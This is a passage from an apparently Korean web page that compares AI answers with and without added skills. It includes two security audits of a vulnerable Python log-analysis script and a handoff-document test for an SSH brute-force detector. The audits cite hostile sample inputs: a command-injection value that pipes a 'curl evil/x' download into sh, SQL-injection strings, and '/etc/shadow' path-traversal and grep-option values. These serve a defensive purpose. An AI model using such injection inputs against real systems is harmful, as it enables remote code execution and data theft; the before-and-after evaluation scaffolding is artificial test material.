+<li><strong>수정:</strong> JSON 등 데이터 전용 포맷을 사용합니다. pickle이 불가피하면 HMAC 서명 검증을 거치고, 파일 권한을 <code>0600</code>, 소유자를 서비스 계정으로 제한합니다.</li>
+</ul>
+<h2>3. SQL 인젝션 (High)</h2>
+<p><strong>코드:</strong> <code>"INSERT INTO hits VALUES ('%s','%s')" % (ip, line)</code></p>
+<ul>
+<li><strong>공격 경로:</strong> <code>line</code>은 로그 내용이므로 공격자가 통제할 수 있습니다. SSH 사용자명이나 HTTP 헤더에 <code>x','y'); ...</code> 또는 <code>'||(SELECT ...)||'</code> 같은 값을 넣어 로그를 오염시키면, 탐지 도구가 처리하는 순간 쿼리가 변조됩니다. 정상 로그라도 작은따옴표가 있으면 쿼리가 깨져 탐지가 누락됩니다.</li>
+<li><strong>영향:</strong></li>
+<li>서브쿼리로 DB 내 다른 데이터를 hits 레코드에 유출합니다.</li>
+<li>허위 탐지 기록을 삽입하거나 기록을 변조합니다.</li>
+<li>탐지 파이프라인 DoS로 이어집니다.</li>
+<li><code>execute()</code>는 단일 구문만 실행하므로 stacked query는 어렵지만, 위 영향만으로도 충분히 위험합니다.</li>
+<li><strong>수정:</strong> 파라미터 바인딩(<code>?</code>)을 사용하고 컬럼명을 명시하며 커넥션을 <code>with</code>/<code>close</code>로 관리합니다.</li>
+</ul>
+<h2>4. 경로 순회 (High)</h2>
+<p><strong>코드:</strong> <code>os.path.join(LOG_DIR, name)</code></p>
+<ul>
+<li><strong>공격 경로:</strong> <code>name=../../etc/shadow</code>로 상위 디렉터리에 접근하거나, <code>name=/etc/shadow</code>처럼 절대경로를 주면 <code>os.path.join</code>이 앞의 <code>LOG_DIR</code>을 버립니다. 심볼릭 링크로도 우회할 수 있습니다.</li>
+<li><strong>영향:</strong> 임의 파일 읽기입니다. 규칙에 매칭된 라인이 <code>hits.db</code>에 저장되므로 민감 파일 내용이 DB로 유출됩니다.</li>
+<li><strong>수정:</strong> <code>realpath</code>로 정규화한 뒤 <code>commonpath</code>로 <code>LOG_DIR</code> 하위인지 검증하거나, 허용 파일명 화이트리스트를 사용합니다.</li>
+</ul>
+<h2>5. 정규식 인젝션 / ReDoS (Medium)</h2>
+<p><strong>코드:</strong> <code>re.search(rule_regex, l)</code></p>
+<ul>
+<li><strong>공격 경로:</strong> 사용자가 지정한 <code>rule</code>에 <code>(a+)+$</code> 같은 패턴을 주거나, 공격자가 로그에 긴 문자열을 심어 정상 규칙을 파국적 백트래킹으로 몰아갑니다.</li>
+<li><strong>영향:</strong> CPU 100%로 탐지 중단(DoS)이 발생합니다. 이는 공격자가 탐지를 회피하는 수단이 되기도 합니다.</li>
+<li><strong>수정:</strong></li>
+<li>규칙을 사전 정의 ID로 제한합니다.</li>
+<li>리터럴 검색이면 <code>re.escape</code>를 씁니다.</li>
+<li>패턴과 라인 길이를 제한합니다.</li>
+<li>선형 시간 엔진(<code>google-re2</code>)을 쓰거나 타임아웃이 있는 별도 프로세스에서 실행합니다.</li>
+</ul>
+<h2>6. grep 사용상의 문제 (Medium)</h2>
+<ul>
+<li><strong>옵션 인젝션:</strong> <code>shell=False</code>로 바꿔도 <code>ip='-f/etc/shadow'</code> 같은 값은 옵션으로 해석됩니다. <code>--</code>와 IP 검증이 필요합니다.</li>
+<li><strong>부정확한 매칭:</strong> <code>.</code>이 정규식 와일드카드라서 <code>1.2.3.4</code>가 <code>1x2y3z4</code>나 <code>11.2.3.45</code>에도 매칭됩니다. 오탐이 생기고 분석 결과를 신뢰할 수 없게 됩니다. <code>-F -w</code> 또는 단어 경계 정규식이 필요합니다.</li>
+<li><strong>예외:</strong> 매칭이 없으면 grep이 종료코드 1을 반환해 <code>CalledProcessError</code>로 비정상 종료합니다.</li>
+</ul>
+<h2>7. 기타 (Low)</h2>
+<ul>
+<li><code>open()</code>을 닫지 않아 파일 핸들이 누수됩니다. <code>read()</code>로 전체를 메모리에 적재하므로 대용량 로그에서 메모리 DoS가 가능합니다. 스트리밍 처리가 필요합니다.</li>
+<li>인코딩 지정이 없고 <code>decode()</code>가 엄격 모드라, 로그에 잘못된 바이트가 섞이면 <code>UnicodeDecodeError</code>로 중단됩니다. 로그 오염만으로 탐지를 끌 수 있습니다. <code>errors='replace'</code>를 사용하세요.</li>
+<li><code>hits.db</code>가 상대경로라 실행 위치(CWD)에 따라 의도치 않은 위치에 생성되거나 공격자가 심어 둔 DB/심링크를 사용하게 될 수 있습니다. 절대경로와 <code>0600</code> 권한을 사용하세요.</li>
+<li><code>save_hit</code>에 저장하는 <code>ip</code>가 라인에서 추출한 값이 아니라 CLI 인자입니다. 모든 hit가 해당 IP로 기록되므로 데이터 무결성에 문제가 있습니다.</li>
+<li><code>sys.argv</code> 개수 검증이 없어 <code>IndexError</code>가 발생합니다.</li>
+</ul>
+<h2>8. 출력 인젝션 (Low)</h2>
+<p><code>print(find_ip_events(ip))</code>는 로그 원문을 그대로 출력합니다. 공격자가 로그에 ANSI/OSC 이스케이프 시퀀스를 넣으면 분석가의 터미널을 조작(화면 위장, 클립보드 쓰기 등)할 수 있습니다. 제어문자를 제거하거나 <code>repr()</code>로 출력하세요.</p>
+<hr />
+<h2>수정 코드 예시</h2>
+<pre><code class="language-python">import os, re, sqlite3, sys, json, ipaddress, hmac, hashlib
+
+LOG_DIR = os.path.realpath('/var/log/app')
+DB_PATH = '/var/lib/loganalyzer/hits.db'
+MAX_RULE_LEN = 200
+MAX_LINE_LEN = 4096
+ALLOWED_LOGS = {'auth.log', 'app.log'}          # 화이트리스트
+
+# 사전 정의 규칙 (사용자 임의 정규식 대신 ID로 선택)
+RULES = {
+    'failed_login': re.compile(r'Failed password for'),
+    'sudo_use':     re.compile(r'sudo:.*COMMAND='),
+}
+
+_CTRL = re.compile(r'[\x00-\x08\x0b-\x1f\x7f-\x9f]')
+def sanitize(s: str) -&gt; str:
+    return _CTRL.sub('?', s)
+
+def safe_log_path(name: str) -&gt; str:
+    if name not in ALLOWED_LOGS:
+        raise ValueError('허용되지 않은 로그 파일')
+    path = os.path.realpath(os.path.join(LOG_DIR, name))
+    if os.path.commonpath([path, LOG_DIR]) != LOG_DIR:
+        raise ValueError('경로 이탈')
+    return path
+
+def iter_log(name):
+    with open(safe_log_path(name), encoding='utf-8', errors='replace') as f:
+        for line in f:
+            yield line.rstrip('\n')[:MAX_LINE_LEN]
+
+def find_ip_events(ip: str):
+    ip = str(ipaddress.ip_address(ip))                # 검증 + 정규화
+    pat = re.compile(r'(?&lt;![\d.])' + re.escape(ip) + r'(?![\d.])')
+    return [l for l in iter_log('auth.log') if pat.search(l)]
+
+def match_rule(rule_id, lines):
+    rule = RULES[rule_id]                             # KeyError → 미등록 규칙 거부
+    return (l for l in lines if rule.search(l))
+
+def save_hit(conn, ip, line):
+    conn.execute(&quot;INSERT INTO hits (ip, line) VALUES (?, ?)&quot;, (ip, line))
+
+def load_state(p, key: bytes):
+    raw = open(p, 'rb').read()
+    sig, body = raw[:32], raw[32:]
+    if not hmac.compare_digest(sig, hmac.new(key, body, hashlib.sha256).digest()):
+        raise ValueError('상태 파일 무결성 검증 실패')
+    return json.loads(body)                           # pickle 사용 금지
+
+if __name__ == '__main__':
+    if len(sys.argv) != 4:
+        sys.exit('usage: tool &lt;logname&gt; &lt;ip&gt; &lt;rule_id&gt;')
+    name, ip, rule_id = sys.argv[1:4]
+    ip = str(ipaddress.ip_address(ip))
+    with sqlite3.connect(DB_PATH) as conn:
+        for l in match_rule(rule_id, iter_log(name)):
+            save_hit(conn, ip, l)
+    for l in find_ip_events(ip):
+        print(sanitize(l))
+</code></pre>
+<h2>추가 권고</h2>
+<ul>
+<li>도구를 최소 권한 전용 계정으로 실행하고, 로그는 읽기 전용으로 마운트합니다.</li>
+<li><code>hits.db</code>와 상태 파일의 소유자·권한(<code>0600</code>)을 제한합니다.</li>
+<li>의존 라이브러리 및 코드에 <code>bandit</code>, <code>semgrep</code>을 적용해 CI에서 재발을 막습니다.</li>
+<li>위 항목 수정 후 인젝션 입력(<code>; id</code>, <code>' OR 1=1 --</code>, <code>../</code>, <code>(a+)+$</code>)에 대한 회귀 테스트를 추가합니다.</li>
+</ul></div><div class='col'><h4>스킬 적용</h4><h1>보안 감사 결과: 로그 분석 탐지 도구</h1>
+<p>정적 검토만 했고 코드는 실행하지 않았다. 호출 경로와 배포 환경은 알 수 없다. 그래서 <code>sys.argv</code>가 운영자 본인 입력인지, 자동화(SOAR, 웹 래퍼, 티켓 연동)에서 넘어오는 값인지에 따라 일부 심각도가 달라진다. 아래 심각도는 후자를 가정한 값이다. 단, 2번(SQL 인젝션)은 로그 내용이 공격자 영향권에 있다는 로그 분석 도구의 기본 전제만으로 성립한다.</p>
+<h2>요약</h2>
+<table>
+<thead>
+<tr>
+<th>#</th>
+<th>결함</th>
+<th>심각도</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1</td>
+<td><code>find_ip_events</code>의 OS 명령 인젝션</td>
+<td>높음~치명</td>
+</tr>
+<tr>
+<td>2</td>
+<td><code>save_hit</code>의 SQL 인젝션 (로그 라인 기원)</td>
+<td>높음</td>
+</tr>
+<tr>
+<td>3</td>
+<td><code>load_log</code>의 경로 순회 / 절대경로 대체</td>
+<td>높음~중간</td>
+</tr>
+<tr>
+<td>4</td>
+<td><code>load_state</code>의 안전하지 않은 pickle 역직렬화</td>
+<td>높음 (잠재, 이 스크립트에서는 호출되지 않음)</td>
+</tr>
+<tr>
+<td>5</td>
+<td>사용자 지정 정규식에 의한 ReDoS</td>
+<td>중간</td>
+</tr>
+<tr>
+<td>6</td>
+<td>탐지 로직 무결성 결함 (grep 정규식 해석, 예외로 인한 탐지 중단, IP 귀속)</td>
+<td>중간~낮음</td>
+</tr>
+<tr>
+<td>7</td>
+<td>자원 및 파일 처리 (전체 로드, 상대경로 DB, 미종료 핸들)</td>
+<td>낮음</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2>1. OS 명령 인젝션 (높음~치명)</h2>
+<p><strong>위치:</strong> <code>find_ip_events</code></p>
+<pre><code class="language-python">subprocess.check_output(f'grep {ip} {LOG_DIR}/auth.log', shell=True)
+</code></pre>
+<p><strong>공격 경로:</strong> <code>ip</code>는 <code>sys.argv[2]</code>이고 셸에 그대로 보간된다.
+- <code>ip = "1.2.3.4; curl evil/x|sh #"</code> 또는 <code>$(...)</code>를 넣으면 임의 명령이 실행된다.
+- 자동화가 로그에서 추출한 IP나 외부 알림 필드를 넘기는 구조라면 원격 공격자가 값을 통제할 수 있다.
+- <code>-f /etc/shadow</code> 같은 값으로 grep 옵션을 주입할 수도 있다.</p>
+<p><strong>영향:</strong> 이 프로세스 권한(로그를 읽을 수 있는 권한이므로 보통 높음)으로 임의 코드가 실행된다. 보안 도구 자체가 침투 경로가 된다.</p>
+<p><strong>수정:</strong> 셸을 쓰지 않고, IP를 엄격히 검증하며, 그냥 Python으로 처리하는 편이 낫다.</p>
+<pre><code class="language-python">import ipaddress
+ip = str(ipaddress.ip_address(ip))   # 형식이 아니면 ValueError
+</code></pre>
+<p>grep을 꼭 써야 한다면 <code>subprocess.run(['grep','-F','-e',ip,'--',path], check=False)</code>처럼 리스트 인자와 <code>-F</code>, <code>--</code>를 쓴다.</p>
+<h2>2. SQL 인젝션 (높음)</h2>
+<p><strong>위치:</strong> <code>save_hit</code></p>
+<pre><code class="language-python">&quot;INSERT INTO hits VALUES ('%s','%s')&quot; % (ip, line)
+</code></pre>
+<p><strong>공격 경로:</strong> <code>line</code>은 로그 한 줄이다. 로그 안의 사용자명, User-Agent, 요청 경로 등은 공격자가 마음대로 심을 수 있다(로그 포이즈닝). 예: <code>x' || (SELECT ...) || '</code>
+- sqlite3의 <code>execute</code>는 다중 구문을 거부하므로 스택 쿼리는 불가능하다. 하지만 서브쿼리로 같은 DB의 다른 테이블 내용을 <code>hits</code>에 끌어넣거나, 값을 위조할 수 있다.
+- 따옴표 하나만 있어도 <code>OperationalError</code>가 나고 메인 루프가 중단된다. 공격자가 의도적으로 따옴표가 든 줄을 남기면 그 뒤의 탐지 결과가 저장되지 않는다. 이는 <strong>탐지 회피</strong>다(6번 참고).</p>
+<p><strong>영향:</strong> 탐지 데이터 위조, 같은 DB 내 데이터 유출, 탐지 파이프라인 중단.</p>
+<p><strong>수정:</strong></p>
+<pre><code class="language-python">conn.execute(&quot;INSERT INTO hits VALUES (?, ?)&quot;, (ip, line))
+</code></pre>
+<p>연결은 반복마다 새로 열지 말고 한 번 열어 <code>with</code>로 트랜잭션과 종료를 관리한다.</p>
+<h2>3. 경로 순회 (높음~중간)</h2>
+<p><strong>위치:</strong> <code>load_log</code></p>
+<pre><code class="language-python">path = os.path.join(LOG_DIR, name)
+</code></pre>
+<p><strong>공격 경로:</strong> <code>name</code>이 <code>/etc/shadow</code>처럼 절대경로이면 <code>os.path.join</code>이 <code>LOG_DIR</code>을 버리고 그 경로를 쓴다. <code>../../etc/passwd</code>도 마찬가지다. 규칙 정규식과 조합하면 임의 파일의 원하는 줄만 골라 <code>hits.db</code>에 저장할 수 있다.</p>
+<p><strong>영향:</strong> 프로세스가 읽을 수 있는 임의 파일의 내용이 노출된다. <code>hits.db</code>가 다른 사용자에게 읽히면 간접 유출이 된다.</p>
+<p><strong>수정:</strong></p>
+<pre><code class="language-python">base = os.path.realpath(LOG_DIR)
+path = os.path.realpath(os.path.join(base, name))
+if os.path.commonpath([base, path]) != base:
+    raise ValueError('invalid log name')
+</code></pre>
+<p>가능하면 허용 목록(<code>auth.log</code>, <code>app.log</code> 등)과 함께 쓴다.</p>
+<h2>4. 안전하지 않은 pickle 역직렬화 (높음, 잠재)</h2>
+<p><strong>위치:</strong> <code>load_state(p)</code> → <code>pickle.load(open(p,'rb'))</code></p>
+<p><strong>현황:</strong> 이 스크립트 안에서는 호출되지 않는다. 하지만 모듈로 import되면 바로 위험해지는 함수다.</p>
+<p><strong>공격 경로:</strong> <code>p</code>가 가리키는 파일을 공격자가 쓸 수 있거나(공유 디렉터리, 캐시, 업로드 경로) 경로를 지정할 수 있으면, <code>__reduce__</code>를 이용한 악성 pickle로 임의 코드가 실행된다.</p>
+<p><strong>수정:</strong> 상태 저장 형식을 JSON 등으로 바꾼다. 불가피하면 HMAC 서명 검증 후에만 로드하고, 파일 권한을 소유자 전용으로 제한한다. 사용하지 않으면 삭제한다.</p>
+<h2>5. ReDoS (중간)</h2>
+<p><strong>위치:</strong> <code>re.search(rule_regex, l)</code></p>
+<p><strong>공격 경로:</strong> 두 가지가 있다.
+- <code>rule</code>을 외부에서 받는 경우, <code>(a+)+$</code> 같은 패턴으로 CPU를 고갈시킬 수 있다.
+- 규칙이 고정이어도 중첩 수량자가 있으면, 공격자가 로그 줄(1.의 로그 포이즈닝 경로)을 길게 만들어 스캔을 멈추게 할 수 있다.</p>
+<p><strong>영향:</strong> 탐지 서비스 중단. 이는 곧 탐지 무력화다.</p>
+<p><strong>수정:</strong> <code>google-re2</code> 바인딩이나 타임아웃을 지원하는 <code>regex</code> 모듈을 쓴다. 사용자 규칙은 길이와 문법을 제한하고, 줄 길이에 상한을 둔다. 규칙은 로딩 시 한 번만 <code>re.compile</code>한다.</p>
+<h2>6. 탐지 로직 무결성 결함 (중간~낮음)</h2>
+<ul>
+<li><strong>grep 정규식 해석:</strong> <code>grep 1.2.3.4</code>의 <code>.</code>는 임의 문자와 매칭된다. <code>1.2.3.4</code>는 <code>1.2.3.45</code>, <code>102030400</code>과도 매칭되어 다른 IP의 이벤트가 섞이거나 잘못 귀속된다. 고정 문자열 <code>-F</code>에 경계 검사가 필요하다.</li>
+<li><strong>종료 코드 처리:</strong> 일치 항목이 없으면 grep이 종료 코드 1을 반환하고 <code>check_output</code>이 <code>CalledProcessError</code>를 던져 스크립트가 비정상 종료한다.</li>
+<li><strong>IP 귀속:</strong> <code>save_hit</code>에 저장하는 <code>ip</code>는 줄에서 추출한 값이 아니라 인자다. 규칙에 걸린 모든 줄이 해당 IP의 이력으로 기록되므로 증적의 신뢰도가 낮다.</li>
+<li><strong>오류 전파:</strong> 2번의 따옴표 한 글자로 루프가 끊기는 문제와 맞물려, 예외 처리가 없는 부분 실패가 침묵 손실로 이어진다.</li>
+</ul>
+<h2>7. 자원 및 파일 처리 (낮음)</h2>
+<ul>
+<li><code>open(path).read()</code>와 <code>open(p,'rb')</code>가 닫히지 않는다(<code>with</code> 사용).</li>
+<li>대용량 로그를 전부 메모리에 올린다. 스트리밍 처리가 필요하다.</li>
+<li>DB 파일이 상대경로(<code>'hits.db'</code>)라 실행 위치(cwd)에 따라 생성된다. 쓰기 가능한 디렉터리에서 실행하면 공격자가 미리 만든 파일이나 심볼릭 링크를 따라갈 수 있다. 절대경로와 <code>0600</code> 권한(<code>os.umask(0o077)</code>)을 쓴다.</li>
+<li>인코딩 지정이 없어 비 UTF-8 바이트가 있으면 예외가 난다(<code>errors='replace'</code>).</li>
+</ul>
+<hr />
+<h2>수정 예시 (핵심 부분)</h2>
+<pre><code class="language-python">import ipaddress, os, re, sqlite3, sys
+from contextlib import closing
+
+LOG_DIR = os.path.realpath('/var/log/app')
+DB = '/var/lib/loganalyzer/hits.db'
+
+def load_log(name):
+    path = os.path.realpath(os.path.join(LOG_DIR, name))
+    if os.path.commonpath([LOG_DIR, path]) != LOG_DIR:
+        raise ValueError('invalid log name')
+    with open(path, encoding='utf-8', errors='replace') as f:
+        return f.read().splitlines()
+
+def find_ip_events(ip):
+    ip = str(ipaddress.ip_address(ip))
+    pat = re.compile(rf'(?&lt;![\d.]){re.escape(ip)}(?![\d.])')
+    return [l for l in load_log('auth.log') if pat.search(l)]
+
+def match_rule(rule_regex, lines):
+    if len(rule_regex) &gt; 200:
+        raise ValueError('rule too long')
+    rx = re.compile(rule_regex)          # 가능하면 re2 / 타임아웃 적용
+    return [l for l in lines if len(l) &lt; 8192 and rx.search(l)]
+
+def save_hits(db, ip, lines):
+    with closing(sqlite3.connect(db)) as conn, conn:
+        conn.executemany(&quot;INSERT INTO hits VALUES (?, ?)&quot;, [(ip, l) for l in lines])
+
+if __name__ == '__main__':
+    name, ip, rule = sys.argv[1:4]
+    ip = str(ipaddress.ip_address(ip))
+    save_hits(DB, ip, match_rule(rule, load_log(name)))
+    print(find_ip_events(ip))
+</code></pre>
+<p><code>load_state</code>는 삭제하거나 JSON과 서명 검증 방식으로 교체한다.</p>
+<h2>우선순위 권고</h2>
+<ol>
+<li>명령 인젝션과 SQL 인젝션을 먼저 고친다. 둘 다 몇 줄이면 되고 영향이 가장 크다.</li>
+<li>경로 순회를 막고 <code>pickle</code>을 제거한다.</li>
+<li>ReDoS 완화와 탐지 로직 보정을 한다.</li>
+</ol>
+<p>호출하는 쪽 코드(누가 <code>argv</code>를 채우는지)와 <code>hits.db</code>를 읽는 후속 도구를 알려주면 1번과 3번의 실제 도달 가능성과 심각도를 더 정확히 판정할 수 있다.</p></div></div></details><p class='src'><a href='https://github.com/cloudflare/security-audit-skill'>https://github.com/cloudflare/security-audit-skill</a></p></div></section><section class='detail' id='d4' role='dialog' aria-modal='true' aria-labelledby='h4'><div class='sheet'><a class='back' href='#top'>← 목록으로</a><div class='dh'><div><div class='kind'>4위 · CLI · Go</div><h2 id='h4'>deja-vu<span class='own'>vshulcz</span></h2><div class='met'><span title='GitHub 스타'><svg viewBox='0 0 24 24'><path d='M12 3.5l2.6 5.3 5.9.9-4.3 4.1 1 5.8L12 16.9l-5.2 2.7 1-5.8-4.3-4.1 5.9-.9z'/></svg><b>1.9k</b></span><span class='wk' title='이번 주 늘어난 스타'>+147 이번 주</span></div></div><button class='pin' data-name='vshulcz/deja-vu' data-kw='[&quot;deja&quot;, &quot;disk&quot;, &quot;indexes&quot;, &quot;logs&quot;, &quot;mcp&quot;, &quot;memory&quot;, &quot;schema&quot;, &quot;search&quot;, &quot;session&quot;, &quot;sub-ms&quot;, &quot;token&quot;, &quot;zero-cloud&quot;]' aria-pressed='false' title='핀: 이 주제를 더 보기'><svg viewBox='0 0 24 24'><path d='M9 3h6l-1 6 3 3v2H7v-2l3-3z'/><path d='M12 14v7'/></svg></button></div><p class='lead'>Go 단일 바이너리로 ~/.claude, ~/.codex 등에 남은 세션 기록을 제자리에서 색인하고 CLI·TUI·MCP 서버·훅으로 검색을 제공한다. LLM 호출과 API 비용이 없고 55개 코딩 에이전트를 지원한다. Claude Code, Codex, Gemini CLI 용 플러그인과 확장도 있다.</p><h3 class='sh'>상세 기능</h3><ul class='feat'><li>설치 전에 쌓인 세션도 바로 검색</li><li>/compact 이후 작업·결정·파일·검증 명령을 복구 패킷으로 주입</li><li>deja handoff 로 에이전트 사이에 목표·결정·남은 일 인계</li><li>deja restore 와 deja blame 으로 덮어쓴 편집 복구와 줄별 세션 추적</li><li>deja sync ssh 로 머신 간 암호화 동기화</li><li>색인 시 자격증명을 가림</li></ul><div class='apply' data-name='vshulcz/deja-vu'><button class='go'>적용</button><button class='undo' hidden>되돌리기</button><span class='how'></span></div><h3 class='sh'>적용 전·후 비교</h3><div class='rh'><div class='vbig same'><b>±0</b><span>차이 없음</span></div><div class='hl'>체크 4/4 → 4/4 (통과 수 같음), 출력 토큰 1,348 → 1,491</div><div class='bars'><span>스킬 없이</span><span class='tr'><i style='width:100%'></i></span><b>4/4</b><span>스킬 적용</span><span class='tr'><i class='af' style='width:100%'></i></span><b>4/4</b></div></div><ul class='ck'><li class='ckh'><span>체크 항목</span><span>전</span><span>후</span><span>변화</span></li><li><span>목표와 지켜야 할 조건(5분, 10회, sliding window)이 빠지지 않는다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;5분 내 로그인 실패 10회 이상&quot;, &quot;Sliding window 방식 채택&quot;, &quot;임계값(5분, 10회)과 sliding window 방식은 변경하지 않는다&quot;. 스킬 적용: &quot;5분 이내 로그인 실패 10회 이상&quot;, &quot;Sliding window 방식 채택&quot;, 섹션 제목 &quot;확정된 결정 (변경 금지)&quot;.</p></details></li><li><span>내린 결정과 폐기한 대안(고정 윈도우 폐기 이유)이 기록된다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;고정 윈도우는 윈도우 경계에 걸친 시도를 놓치므로 폐기했다. 다시 도입하지 않는다.&quot; 스킬 적용: &quot;고정 윈도우는 폐기. 윈도우 경계에 걸친 실패를 놓치는 문제가 있다.&quot; 두 답 모두 allowlist.txt 분리도 적었다.</p></details></li><li><span>수정한 파일 목록과 통과한 검사(12개 통과 명령)가 정확히 기록된다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: 파일 3개를 표로 정리하고 &quot;pytest tests/test_detect.py 에서 12개 통과&quot;라고 적었다. 스킬 적용: 파일 3개를 나열하고 &quot;실행: pytest tests/test_detect.py / 결과: 12개 통과&quot;라고 적었다.</p></details></li><li><span>남은 일(IPv6 실패 2개, JSON 형식 미정)과 다음 첫 행동이 구체적으로 적힌다</span><span class='dot y'>✓</span><span class='dot y'>✓</span><span class='chg eq'>같음</span><details><summary>근거</summary><p>스킬 없이: &quot;IPv6 파싱 실패 2건 수정&quot;, &quot;결과 JSON 출력 형식 결정 및 구현&quot;, 첫 행동은 &quot;pytest tests/test_detect.py -v&quot;. 스킬 적용: &quot;IPv6 파싱 실패 (2건)&quot;, &quot;결과 JSON 출력 형식 미정&quot;, 첫 행동은 &quot;pytest tests/test_detect.py -v로 실패한 2개 테스트와 에러 메시지를 확인한다&quot;.</p></details></li></ul><div class='cost'><div><b>계속 쓸까</b>이 과제에서는 차이 없음</div><div><b>출력 길이 (비용 참고)</b>1,348 → 1,491 토큰 (+11%)</div><div><b>한계</b>실제 세션 색인과 deja handoff 명령은 실행하지 못했고 지시문 효과만 비교. 스킬 쪽은 사용자가 말하지 않은 deja 검증 문구와 중단 지점 추정을 넣음. 1회 실행.</div><div><b>방법</b>같은 모델·같은 과제로 스킬 없이 한 번, 넣고 한 번. 채점기는 어느 쪽이 스킬인지 모름</div></div><details class='plan'><summary><b>측정 플랜</b></summary><div class='kv' style='margin-top:10px'><b>가설</b><span>핸드오프 지침이 있으면 세션이 끊겨도 다음 세션이나 다른 에이전트가 목표·결정·검증 상태·남은 일을 빠짐없이 이어받는다.</span><b>과제</b><span>SSH 무차별 대입 탐지 스크립트 작업의 Claude Code 세션 상태를 Codex 가 이어받을 핸드오프 문서로 쓴다.</span><b>지표</b><span><ul style='margin:0;padding-left:18px'><li>목표와 조건 보존</li><li>결정과 폐기한 대안 기록</li><li>수정 파일과 통과한 검사 정확 기록</li><li>남은 일과 다음 첫 행동 구체화</li></ul></span><b>통과 기준</b><span>체크 통과 수가 늘면 좋아진 것</span><b>측정 안 될 때</b><span>측정이 안 되면 README 근거로 정적 점검</span></div></details><details><summary>실험 과제 원문</summary><p class='muted'>내가 Claude Code 에서 SSH 무차별 대입 탐지 스크립트 작업을 하다 세션이 끊긴다. 지금까지: 목표는 auth.log 에서 5분 내 실패 10회 이상 IP 탐지. 결정: sliding window 방식 채택, 고정 윈도우는 경계 누락으로 폐기, 허용 IP 목록은 allowlist.txt 로 분리. 수정 파일: detect_bruteforce.py, allowlist.txt, tests/test_detect.py. 통과한 검사: pytest tests/test_detect.py (12개 통과). 실패/미완: IPv6 주소 파싱 테스트 2개 실패, 결과 JSON 출력 형식 미정. 다음에 Codex 로 이어서 작업한다. Codex 가 바로 이어받을 수 있는 핸드오프 문서를 써라.</p></details><details><summary>전·후 답 원문 나란히 보기</summary><div class='cols'><div class='col'><h4>스킬 없이</h4><h1>핸드오프: SSH 무차별 대입 탐지 스크립트</h1>
+<h2>목표</h2>
+<p><code>auth.log</code>에서 <strong>5분 내 로그인 실패 10회 이상</strong>인 IP를 탐지한다.</p>
+<h2>확정된 결정</h2>
+<ul>
+<li><strong>Sliding window 방식 채택.</strong> 고정 윈도우는 윈도우 경계에 걸친 시도를 놓치므로 폐기했다. 다시 도입하지 않는다.</li>
+<li><strong>허용 IP 목록은 <code>allowlist.txt</code>로 분리</strong>한다. 코드에 하드코딩하지 않는다.</li>
+</ul>
+<h2>수정한 파일</h2>
+<table>
+<thead>
+<tr>
+<th>파일</th>
+<th>비고</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>detect_bruteforce.py</code></td>
+<td>탐지 본체</td>
+</tr>
+<tr>
+<td><code>allowlist.txt</code></td>
+<td>허용 IP 목록</td>
+</tr>
+<tr>
+<td><code>tests/test_detect.py</code></td>
+<td>테스트</td>
+</tr>
+</tbody>
+</table>
+<h2>현재 상태</h2>
+<ul>
+<li>통과: <code>pytest tests/test_detect.py</code> 에서 12개 통과</li>
+<li>실패: <strong>IPv6 주소 파싱 테스트 2개</strong></li>
+<li>미정: <strong>결과 JSON 출력 형식</strong></li>
+</ul>
+<p>이 문서를 쓰는 시점에는 통과 12개와 실패 2개가 같은 실행의 결과인지 따로 확인하지 못했다. 먼저 전체 pytest를 돌려 정확한 수치를 확인한다.</p>
+<h2>남은 작업 (우선순위 순)</h2>
+<ol>
+<li><strong>IPv6 파싱 실패 2건 수정</strong></li>
+<li>실패한 테스트 이름과 에러 메시지부터 확인한다.</li>
+<li>IPv6 주소를 파싱할 때 <code>:</code>를 구분자로 잘못 처리하거나, IPv4만 가정한 정규식이 원인일 가능성이 있다. 코드를 확인하기 전에는 추측일 뿐이다.</li>
+<li>allowlist 비교 시 IPv6 표기 정규화(축약형, 대소문자)도 함께 확인한다.</li>
+<li><strong>결과 JSON 출력 형식 결정 및 구현</strong></li>
+<li>아직 정해진 스키마가 없다. 사용자와 확정한 뒤 구현한다.</li>
+<li>제안(미확정): IP별로 <code>ip</code>, <code>failure_count</code>, <code>first_seen</code>, <code>last_seen</code>, 탐지에 사용한 윈도우 정보를 포함한다.</li>
+<li>스키마가 확정되면 이를 검증하는 테스트를 추가한다.</li>
+<li>위 두 작업 후 전체 테스트를 다시 실행해 모두 통과하는지 확인한다.</li>
+</ol>
+<h2>이어받는 절차</h2>
+<pre><code class="language-bash">pytest tests/test_detect.py -v   # 현재 실패 지점 확인
+</code></pre>
+<ul>
+<li>위 세 파일부터 읽고 시작한다.</li>
+<li>탐지 임계값(5분, 10회)과 sliding window 방식은 변경하지 않는다.</li>
+</ul>
+<h2>주의</h2>
+<ul>
+<li>이 문서에 없는 내용(함수 구조, 로그 포맷 세부사항 등)은 코드에서 직접 확인한다.</li>
+<li>JSON 스키마처럼 사용자 결정이 필요한 항목은 임의로 확정하지 말고 먼저 확인한다.</li>
+</ul></div><div class='col'><h4>스킬 적용</h4><h1>핸드오프: SSH 무차별 대입 탐지 스크립트</h1>
+<blockquote>
+<p>대상: Codex / 출처: Claude Code 세션 (중간에 끊김)
+아래 내용은 사용자가 전달한 요약 기준이며, 로컬 세션 기록(<code>deja</code>)으로 따로 검증하지 않았다.</p>
+</blockquote>
+<h2>1. 목표</h2>
+<p><code>auth.log</code>에서 <strong>5분 이내 로그인 실패 10회 이상</strong>인 IP를 탐지한다.</p>
+<h2>2. 확정된 결정 (변경 금지)</h2>
+<ul>
+<li><strong>Sliding window 방식 채택.</strong></li>
+<li><strong>고정 윈도우는 폐기.</strong> 윈도우 경계에 걸친 실패를 놓치는 문제가 있다.</li>
+<li><strong>허용 IP 목록은 <code>allowlist.txt</code>로 분리.</strong> 코드에 하드코딩하지 않는다.</li>
+</ul>
+<h2>3. 수정된 파일</h2>
+<ul>
+<li><code>detect_bruteforce.py</code>: 탐지 로직 본체</li>
+<li><code>allowlist.txt</code>: 허용 IP 목록</li>
+<li><code>tests/test_detect.py</code>: 테스트</li>
+</ul>
+<h2>4. 검증 현황</h2>
+<ul>
